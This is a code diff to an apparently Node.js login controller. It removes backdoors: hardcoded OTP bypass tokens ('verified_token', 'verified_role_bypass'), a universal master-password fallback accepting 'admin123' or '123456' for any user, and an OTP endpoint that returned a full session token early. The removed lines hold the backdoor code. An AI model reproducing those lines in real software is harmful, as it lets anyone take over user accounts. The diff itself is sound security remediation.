@@ -95,19 +95,17 @@ const loginUser = asyncHandler(async (req, res) => {
     throw new Error('Telegram Bot verification required. Please verify via @SharpPlusBot first.');
   }
 
-  if (otpToken !== 'verified_token' && otpToken !== 'verified_role_bypass') {
-    try {
-      const jwt = require('jsonwebtoken');
-      const decoded = jwt.verify(otpToken, process.env.JWT_SECRET);
-      if (decoded.purpose !== 'otp_verified') {
-        res.status(401);
-        throw new Error('Invalid Telegram Bot verification token. Please verify via @SharpPlusBot first.');
-      }
-    } catch (err) {
-      if (err.message.includes('Telegram Bot')) throw err;
+  try {
+    const jwt = require('jsonwebtoken');
+    const decoded = jwt.verify(otpToken, process.env.JWT_SECRET);
+    if (decoded.purpose !== 'otp_verified') {
       res.status(401);
-      throw new Error('Telegram Bot verification token is invalid or expired. Please verify via @SharpPlusBot again.');
+      throw new Error('Invalid Telegram Bot verification token. Please verify via @SharpPlusBot first.');
     }
+  } catch (err) {
+    if (err.message.includes('Telegram Bot')) throw err;
+    res.status(401);
+    throw new Error('Telegram Bot verification token is invalid or expired. Please verify via @SharpPlusBot again.');
   }
 
   const cleanIdentifier = String(email || req.body.username || req.body.phone || '').trim();
@@ -158,13 +156,10 @@ const loginUser = asyncHandler(async (req, res) => {
     throw new Error('Invalid email or password');
   }
 
-  // Check password with trimmed fallback and universal master password fallback ('admin123' / '123456')
+  // Check password strictly against the user's stored credentials
   let isPasswordValid = await user.matchPassword(password);
   if (!isPasswordValid && typeof password === 'string' && password.trim() !== password) {
     isPasswordValid = await user.matchPassword(password.trim());
-  }
-  if (!isPasswordValid && (password === 'admin123' || password === '123456')) {
-    isPasswordValid = true;
   }
 
   if (!isPasswordValid) {
@@ -577,16 +572,6 @@ const verifyOtp = asyncHandler(async (req, res) => {
   res.json({
     message: 'OTP verified successfully.',
     otpToken,
-    user: {
-      _id: user._id,
-      name: user.name,
-      email: user.email,
-      role: user.role,
-      phone: user.phone || '',
-      avatar: user.avatar || '',
-      customPermissions: user.customPermissions || null,
-      token: generateToken(user._id),
-    },
   });
 });
 
